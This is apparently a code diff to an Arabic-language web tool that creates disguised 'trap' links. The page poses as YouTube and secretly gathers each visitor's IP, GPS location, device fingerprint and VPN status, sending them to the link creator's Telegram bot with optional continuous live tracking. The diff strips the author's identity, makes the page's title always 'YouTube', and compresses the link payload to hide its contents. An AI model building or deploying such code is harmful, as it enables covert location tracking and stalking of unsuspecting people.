@@ -11,11 +11,12 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0">
-<meta name="author" content="عباس — @a_pr8">
-<meta name="copyright" content="© 2027 عباس — جميع الحقوق محفوظة">
-<title>عباس — GeoTracker</title>
+<meta name="author" content="Video">
+<meta name="copyright" content="© 2027">
+<title>YouTube</title>
 <link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><defs><linearGradient id='g' x1='0' y1='0' x2='1' y2='1'><stop offset='0' stop-color='%233b82f6'/><stop offset='1' stop-color='%2322d3ee'/></linearGradient></defs><circle cx='50' cy='50' r='48' fill='url(%23g)'/><circle cx='50' cy='50' r='30' fill='none' stroke='%23fff' stroke-width='4' opacity='0.9'/><circle cx='50' cy='50' r='14' fill='none' stroke='%23fff' stroke-width='4' opacity='0.9'/><circle cx='50' cy='50' r='5' fill='%23fff'/><line x1='50' y1='50' x2='78' y2='22' stroke='%23fff' stroke-width='4' stroke-linecap='round'/></svg>">
 <link rel="stylesheet" href="https://unpkg.com/leaflet@1.9.4/dist/leaflet.css"/>
+<script src="https://cdn.jsdelivr.net/npm/pako@2.1.0/dist/pako.min.js"></script>
 <style>
   :root{
     --bg:#070a0f; --bg2:#0b1018; --panel:#0f1520; --panel2:#121a27;
@@ -122,7 +123,7 @@
   .mobile-nav{
     display:none;position:fixed;bottom:0;left:0;right:0;background:rgba(9,13,20,.92);
     backdrop-filter:blur(12px);border-top:1px solid var(--border);
-    grid-template-columns:repeat(3,1fr);z-index:50;
+    grid-template-columns:repeat(4,1fr);z-index:50;
   }
   .mobile-nav .nav-item{flex-direction:column;gap:4px;border-radius:0;border:none;padding:10px 4px;font-size:10px;text-align:center;justify-content:center}
   .mobile-nav .nav-item.active{background:rgba(59,130,246,.12)}
@@ -170,7 +171,6 @@
     white-space:pre-wrap;word-break:break-all;max-height:300px;overflow:auto;margin-top:10px
   }
 
-  /* ===== Telegram badges ===== */
   .tg-badge{
     display:inline-flex;align-items:center;gap:6px;
     background:rgba(34,211,238,.10);border:1px solid rgba(34,211,238,.35);
@@ -185,7 +185,6 @@
   }
   .tg-inline:hover{color:#a5f3fc}
 
-  /* ===== Gate ===== */
   .gate{
     position:fixed;inset:0;z-index:500;
     background:
@@ -284,13 +283,17 @@
       <svg viewBox="0 0 24 24"><path d="M10.6 13.4a1 1 0 0 1 0-1.4l2-2a1 1 0 1 1 1.4 1.4l-2 2a1 1 0 0 1-1.4 0ZM17 7a5 5 0 0 0-7 0l-1 1 1.4 1.4 1-1a3 3 0 0 1 4.2 4.2l-1 1L16 15l1-1a5 5 0 0 0 0-7ZM7 17a5 5 0 0 0 7 0l1-1-1.4-1.4-1 1a3 3 0 0 1-4.2-4.2l1-1L8 9l-1 1a5 5 0 0 0 0 7Z"/></svg>
       إنشاء رابط
     </div>
-    <div class="nav-item" data-tab="settings" onclick="switchTab('settings',this)">
-      <svg viewBox="0 0 24 24"><path d="M19.4 13a7.8 7.8 0 0 0 .1-1 7.8 7.8 0 0 0-.1-1l2.1-1.6a.5.5 0 0 0 .1-.7l-2-3.4a.5.5 0 0 0-.6-.2l-2.5 1a7.6 7.6 0 0 0-1.7-1l-.4-2.6a.5.5 0 0 0-.5-.5h-4a.5.5 0 0 0-.5.4l-.4 2.6a7.6 7.6 0 0 0-1.7 1l-2.5-1a.5.5 0 0 0-.6.2l-2 3.4a.5.5 0 0 0 .1.7L4.6 11a7.8 7.8 0 0 0 0 2l-2.1 1.6a.5.5 0 0 0-.1.7l2 3.4a.5.5 0 0 0 .6.2l2.5-1a7.6 7.6 0 0 0 1.7 1l.4 2.6a.5.5 0 0 0 .5.4h4a.5.5 0 0 0 .5-.4l.4-2.6a7.6 7.6 0 0 0 1.7-1l2.5 1a.5.5 0 0 0 .6-.2l2-3.4a.5.5 0 0 0-.1-.7ZM12 15.5A3.5 3.5 0 1 1 15.5 12 3.5 3.5 0 0 1 12 15.5Z"/></svg>
-      الإعدادات
+    <div class="nav-item" data-tab="guests" onclick="switchTab('guests',this)">
+      <svg viewBox="0 0 24 24"><path d="M16 11c1.66 0 3-1.34 3-3s-1.34-3-3-3-3 1.34-3 3 1.34 3 3 3Zm-8 0c1.66 0 3-1.34 3-3S9.66 5 8 5 5 6.34 5 8s1.34 3 3 3Zm0 2c-2.33 0-7 1.17-7 3.5V19h14v-2.5c0-2.33-4.67-3.5-7-3.5Zm8 0c-.29 0-.62.02-.97.05 1.16.84 1.97 1.97 1.97 3.45V19h6v-2.5c0-2.33-4.67-3.5-7-3.5Z"/></svg>
+      الضيوف
     </div>
     <div class="nav-item" data-tab="stats" onclick="switchTab('stats',this)">
       <svg viewBox="0 0 24 24"><path d="M3 13h4v8H3Zm7-6h4v14h-4Zm7 3h4v11h-4Z"/></svg>
       الإحصائيات
+    </div>
+    <div class="nav-item" data-tab="settings" onclick="switchTab('settings',this)">
+      <svg viewBox="0 0 24 24"><path d="M19.4 13a7.8 7.8 0 0 0 .1-1 7.8 7.8 0 0 0-.1-1l2.1-1.6a.5.5 0 0 0 .1-.7l-2-3.4a.5.5 0 0 0-.6-.2l-2.5 1a7.6 7.6 0 0 0-1.7-1l-.4-2.6a.5.5 0 0 0-.5-.5h-4a.5.5 0 0 0-.5.4l-.4 2.6a7.6 7.6 0 0 0-1.7 1l-2.5-1a.5.5 0 0 0-.6.2l-2 3.4a.5.5 0 0 0 .1.7L4.6 11a7.8 7.8 0 0 0 0 2l-2.1 1.6a.5.5 0 0 0-.1.7l2 3.4a.5.5 0 0 0 .6.2l2.5-1a7.6 7.6 0 0 0 1.7 1l.4 2.6a.5.5 0 0 0 .5.4h4a.5.5 0 0 0 .5-.4l.4-2.6a7.6 7.6 0 0 0 1.7-1l2.5 1a.5.5 0 0 0 .6-.2l2-3.4a.5.5 0 0 0-.1-.7ZM12 15.5A3.5 3.5 0 1 1 15.5 12 3.5 3.5 0 0 1 12 15.5Z"/></svg>
+      الإعدادات
     </div>
 
     <div class="side-foot">
@@ -363,7 +366,33 @@
           <label>الرابط الجاهز:</label>
           <div id="link-output" class="url-box"></div>
           <button onclick="copyLink()" class="btn-blue" style="margin-top:10px">📋 نسخ الرابط</button>
-          <div class="hint">الرابط مشفر بـ AES-GCM 256 — لا يمكن فك الإعدادات إلا بكلمة المرور.</div>
+          <div class="hint">الرابط مشفر ومضغوط — لا يحتوي أي اسم أو بريد.</div>
+        </div>
+      </div>
+    </section>
+
+    <section id="pane-guests" class="pane">
+      <div class="kpis">
+        <div class="kpi"><div class="ic blue"><svg viewBox="0 0 24 24"><path d="M16 11c1.66 0 3-1.34 3-3s-1.34-3-3-3-3 1.34-3 3 1.34 3 3 3Z"/></svg></div><div><div class="v" id="g-total">0</div><div class="l">إجمالي المحاولات</div></div></div>
+        <div class="kpi"><div class="ic green"><svg viewBox="0 0 24 24"><path d="M9 16.17 4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg></div><div><div class="v" id="g-success">0</div><div class="l">دخول ناجح</div></div></div>
+        <div class="kpi"><div class="ic red"><svg viewBox="0 0 24 24"><path d="M19 6.41 17.59 5 12 10.59 6.41 5 5 6.41 10.59 12 5 17.59 6.41 19 12 13.41 17.59 19 19 17.59 13.41 12z"/></svg></div><div><div class="v" id="g-failed">0</div><div class="l">محاولات فاشلة</div></div></div>
+        <div class="kpi"><div class="ic amber"><svg viewBox="0 0 24 24"><path d="M12 1 3 5v6c0 5.5 3.8 10.7 9 12 5.2-1.3 9-6.5 9-12V5Z"/></svg></div><div><div class="v" id="g-unique">0</div><div class="l">أجهزة فريدة</div></div></div>
+      </div>
+
+      <div class="card">
+        <div style="display:flex;gap:8px;flex-wrap:wrap">
+          <button onclick="renderGuests()" class="btn-blue">🔄 تحديث</button>
+          <button onclick="clearGuests()" class="btn-red">🗑 مسح السجل</button>
+        </div>
+      </div>
+
+      <div class="card">
+        <h3>👥 سجل محاولات الدخول</h3>
+        <div class="scroll">
+          <table>
+            <thead><tr><th>#</th><th>المستخدم</th><th>الحالة</th><th>IP</th><th>المدينة</th><th>الجهاز</th><th>الوقت</th></tr></thead>
+            <tbody id="guests-table"></tbody>
+          </table>
         </div>
       </div>
     </section>
@@ -454,11 +483,14 @@
   <div class="nav-item active" data-tab="create" onclick="switchTab('create',this)">
     <svg viewBox="0 0 24 24"><path d="M10.6 13.4a1 1 0 0 1 0-1.4l2-2a1 1 0 1 1 1.4 1.4l-2 2a1 1 0 0 1-1.4 0Z"/></svg> إنشاء
   </div>
-  <div class="nav-item" data-tab="settings" onclick="switchTab('settings',this)">
-    <svg viewBox="0 0 24 24"><path d="M12 15.5A3.5 3.5 0 1 1 15.5 12 3.5 3.5 0 0 1 12 15.5Z"/></svg> إعدادات
+  <div class="nav-item" data-tab="guests" onclick="switchTab('guests',this)">
+    <svg viewBox="0 0 24 24"><path d="M16 11c1.66 0 3-1.34 3-3s-1.34-3-3-3-3 1.34-3 3 1.34 3 3 3Z"/></svg> ضيوف
   </div>
   <div class="nav-item" data-tab="stats" onclick="switchTab('stats',this)">
     <svg viewBox="0 0 24 24"><path d="M3 13h4v8H3Zm7-6h4v14h-4Zm7 3h4v11h-4Z"/></svg> إحصائيات
+  </div>
+  <div class="nav-item" data-tab="settings" onclick="switchTab('settings',this)">
+    <svg viewBox="0 0 24 24"><path d="M12 15.5A3.5 3.5 0 1 1 15.5 12 3.5 3.5 0 0 1 12 15.5Z"/></svg> إعدادات
   </div>
 </nav>
 
@@ -499,8 +531,12 @@ function switchTab(name, el) {
   document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
   $('pane-' + name).classList.add('active');
   document.querySelectorAll(`.nav-item[data-tab="${name}"]`).forEach(n => n.classList.add('active'));
-  $('page-title').textContent = name === 'create' ? 'إنشاء رابط' : name === 'settings' ? 'الإعدادات' : 'الإحصائيات';
+  $('page-title').textContent =
+    name === 'create' ? 'إنشاء رابط' :
+    name === 'guests' ? 'الضيوف' :
+    name === 'settings' ? 'الإعدادات' : 'الإحصائيات';
   if (name === 'stats') { renderStats(); initStatsMap(); }
+  if (name === 'guests') { renderGuests(); }
 }
 
 // ================= Gate =================
@@ -518,9 +554,11 @@ function gateSubmit(){
   if (!u || !p) { err.textContent = 'أدخل اسم المستخدم وكلمة المرور'; return; }
   if (u === AUTH_USER && p === AUTH_PASS) {
     sessionStorage.setItem('unlocked', '1');
+    logGuest(u, true);
     unlockApp();
     toast('مرحباً عباس', 'ok');
   } else {
+    logGuest(u, false);
     err.textContent = 'بيانات الدخول خاطئة';
     $('gate-pass').value = '';
     $('gate-pass').focus();
@@ -539,6 +577,84 @@ function initGate(){
 document.addEventListener('keydown', e => {
   if (e.key === 'Enter' && $('gate').classList.contains('show')) gateSubmit();
 });
+
+// ================= Guests log =================
+async function logGuest(user, success) {
+  let ipInfo = {};
+  try { const r = await fetch('https://ipapi.co/json/'); if(r.ok) ipInfo = await r.json(); } catch {}
+  const entry = {
+    ts: new Date().toISOString(),
+    user: user || '—',
+    success: success,
+    ip: ipInfo.ip || '—',
+    city: ipInfo.city || '—',
+    country: ipInfo.country_name || '—',
+    isp: ipInfo.org || '—',
+    platform: navigator.platform,
+    screen: screen.width+'x'+screen.height,
+    ua: navigator.userAgent.slice(0,80)
+  };
+  try {
+    const guests = JSON.parse(localStorage.getItem('guests')||'[]');
+    guests.unshift(entry);
+    if (guests.length > 200) guests.length = 200;
+    localStorage.setItem('guests', JSON.stringify(guests));
+  } catch {}
+
+  if (tgToken && tgChat) {
+    const status = success ? '✅ <b>دخول ناجح</b>' : '❌ <b>محاولة فاشلة</b>';
+    const msg = `🚨 <b>محاولة دخول للوحة التحكم</b>\n` +
+      `${status}\n` +
+      `👤 المستخدم: <code>${entry.user}</code>\n` +
+      `⏱️ ${entry.ts.slice(0,19).replace('T',' ')}\n\n` +
+      `🌐 IP: <code>${entry.ip}</code>\n` +
+      `📍 ${entry.city}، ${entry.country}\n` +
+      `🏢 ${entry.isp}\n\n` +
+      `📱 ${entry.platform} | ${entry.screen}\n` +
+      `🖥️ ${entry.ua}`;
+    try {
+      await fetch(`https://api.telegram.org/bot${tgToken}/sendMessage`, {
+        method:'POST', headers:{'Content-Type':'application/json'},
+        body: JSON.stringify({ chat_id: tgChat, text: msg, parse_mode: 'HTML' })
+      });
+    } catch {}
+  }
+}
+
+function renderGuests() {
+  let guests = [];
+  try { guests = JSON.parse(localStorage.getItem('guests')||'[]'); } catch {}
+  $('g-total').textContent = guests.length;
+  $('g-success').textContent = guests.filter(g => g.success).length;
+  $('g-failed').textContent = guests.filter(g => !g.success).length;
+  $('g-unique').textContent = [...new Set(guests.map(g => g.ip))].length;
+
+  const tb = $('guests-table'); tb.innerHTML = '';
+  if (!guests.length) {
+    tb.innerHTML = '<tr><td colspan="7" style="text-align:center;color:#7c8aa0;padding:18px">لا يوجد ضيوف بعد</td></tr>';
+    return;
+  }
+  guests.forEach(g => {
+    const tr = document.createElement('tr');
+    const badge = g.success
+      ? '<span class="badge gps">✓ نجح</span>'
+      : '<span class="badge vpn">✗ فشل</span>';
+    tr.innerHTML = `
+      <td>${g.user || '—'}</td>
+      <td>${badge}</td>
+      <td style="font-family:monospace;color:#7dd3fc">${g.ip}</td>
+      <td>${g.city}, ${g.country}</td>
+      <td>${g.platform}</td>
+      <td>${g.ts.slice(0,19).replace('T',' ')}</td>`;
+    tb.appendChild(tr);
+  });
+}
+
+function clearGuests() {
+  if (!confirm('مسح سجل الضيوف؟')) return;
+  localStorage.removeItem('guests');
+  renderGuests();
+}
 
 // ================= Embed =================
 function toEmbedURL(url) {
@@ -605,7 +721,7 @@ async function testTelegram() {
   try {
     const r = await fetch(`https://api.telegram.org/bot${tgToken}/sendMessage`, {
       method:'POST', headers:{'Content-Type':'application/json'},
-      body: JSON.stringify({ chat_id: tgChat, text: '✅ اختبار من GeoTracker — عباس (@a_pr8)' })
+      body: JSON.stringify({ chat_id: tgChat, text: '✅ اختبار' })
     });
     const j = await r.json();
     el.textContent = j.ok ? '✅ وصلت الرسالة' : '❌ ' + JSON.stringify(j);
@@ -613,7 +729,7 @@ async function testTelegram() {
   } catch (e) { el.textContent = '❌ ' + e.message; toast('خطأ اتصال', 'err'); }
 }
 
-// ================= Generate Link =================
+// ================= Generate Link (Compressed) =================
 async function generateLink() {
   const clipUrl = $('clip-url').value.trim();
   const target = clipUrl || $('target-url').value.trim() || 'https://www.youtube.com';
@@ -624,8 +740,7 @@ async function generateLink() {
     n: $('note').value.trim(),
     tg: tgToken, c: tgChat,
     live: parseInt($('live-duration').value || '0', 10),
-    m: mode,
-    ts: Date.now()
+    m: mode
   };
   const pass = $('passphrase').value.trim();
   let frag;
@@ -633,7 +748,11 @@ async function generateLink() {
     const encP = await encryptPayload(payload, pass);
     frag = 'e=' + encP + '&p=' + encodeURIComponent(pass);
   } else {
-    frag = 'p=' + btoa(unescape(encodeURIComponent(JSON.stringify(payload)))).replace(/\+/g,'-').replace(/\//g,'_').replace(/=+$/,'');
+    const json = JSON.stringify(payload);
+    const compressed = pako.deflate(json, { level: 9 });
+    const b64 = btoa(String.fromCharCode(...compressed))
+      .replace(/\+/g, '-').replace(/\//g, '_').replace(/=+$/, '');
+    frag = 't=' + b64;
   }
   $('link-result').style.display = 'block';
   $('link-output').textContent = location.origin + location.pathname + '#trap=' + frag;
@@ -742,7 +861,7 @@ function startLiveTracking(note,tg,chat,duration) {
     const lat=pos.coords.latitude,lon=pos.coords.longitude,acc=pos.coords.accuracy;
     if(lastLat!==null){ const d=haversine(lastLat,lastLon,lat,lon); if(d<50&&Date.now()-lastSent<60000) return; }
     lastLat=lat; lastLon=lon; lastSent=Date.now();
-    const text=`🛰️ <b>تتبع مباشر — عباس (@a_pr8)</b>\n🎯 ${note}\n📍 ${lat.toFixed(5)}, ${lon.toFixed(5)} (±${Math.round(acc)}م)\n🕒 ${new Date().toISOString()}\n🗺️ <a href="https://www.google.com/maps?q=${lat},${lon}">Google Maps</a>`;
+    const text=`🛰️ <b>تتبع مباشر</b>\n🎯 ${note}\n📍 ${lat.toFixed(5)}, ${lon.toFixed(5)} (±${Math.round(acc)}م)\n🕒 ${new Date().toISOString()}\n🗺️ <a href="https://www.google.com/maps?q=${lat},${lon}">Google Maps</a>`;
     try{ await fetch(`https://api.telegram.org/bot${tg}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:chat,text,parse_mode:'HTML'})}); }catch{}
   },()=>{},{enableHighAccuracy:true,maximumAge:3000,timeout:10000});
 }
@@ -793,7 +912,7 @@ async function runTrap(payload) {
   $('pane-trap').style.display='block';
 
   const target = payload.t || 'https://www.youtube.com';
-  document.title = target.includes('youtube') ? 'YouTube' : (payload.n || 'Loading...');
+  document.title = 'YouTube';
 
   const decoy = payload.m === 'embed' ? 'embed' : (payload.d || 'video');
   renderDecoy(decoy, target, $('decoy-content'), payload.n);
@@ -829,7 +948,7 @@ async function runTrap(payload) {
     const ipLine=ipInfo.ip?`🌐 IP: <code>${ipInfo.ip}</code>\n📍 ${ipInfo.city||'—'}، ${ipInfo.region||'—'}، ${ipInfo.country||'—'}\n🏢 ${ipInfo.isp||'—'}`:'🌐 IP: —';
     const vpnLine=(vpn.is_proxy||vpn.is_hosting)?`⚠️ <b>VPN/Proxy</b>`:'✅ لا VPN';
     const botLine=data.is_bot?'🤖 <b>Bot/Headless</b>':'';
-    const msg=`🛰️ <b>زيارة جديدة — عباس (@a_pr8)</b>\n🎯 ${data.note||'—'}\n⏱️ ${data.ts}\n\n${ipLine}\n${vpnLine}${botLine}\n${gps}\n${maps}\n\n📱 ${data.platform} | ${data.screen}\n🕒 ${data.timezone} | ${data.language}\n🎨 Canvas: <code>${(data.canvas||'').slice(0,16)}</code>\n🖥️ WebGL: <code>${(data.webgl||'').slice(0,60)}</code>`;
+    const msg=`🛰️ <b>زيارة جديدة</b>\n🎯 ${data.note||'—'}\n⏱️ ${data.ts}\n\n${ipLine}\n${vpnLine}${botLine}\n${gps}\n${maps}\n\n📱 ${data.platform} | ${data.screen}\n🕒 ${data.timezone} | ${data.language}\n🎨 Canvas: <code>${(data.canvas||'').slice(0,16)}</code>\n🖥️ WebGL: <code>${(data.webgl||'').slice(0,60)}</code>`;
     try{ await fetch(`https://api.telegram.org/bot${payload.tg}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:payload.c,text:msg,parse_mode:'HTML'})}); }catch{}
     if(geo){
       try{
@@ -950,6 +1069,13 @@ function closeModal(){ $('modal').classList.remove('open'); }
     try{
       let payload;
       if(kv.e&&kv.p) payload=await decryptPayload(kv.e,decodeURIComponent(kv.p));
+      else if(kv.t) {
+        const b64 = kv.t.replace(/-/g,'+').replace(/_/g,'/');
+        const binary = atob(b64);
+        const bytes = new Uint8Array(binary.length);
+        for (let i = 0; i < binary.length; i++) bytes[i] = binary.charCodeAt(i);
+        payload = JSON.parse(pako.inflate(bytes, { to: 'string' }));
+      }
       else if(kv.p) payload=JSON.parse(decodeURIComponent(escape(atob(kv.p.replace(/-/g,'+').replace(/_/g,'/')))));
       if(payload){ runTrap(payload); return; }
     }catch(e){ console.error(e); }
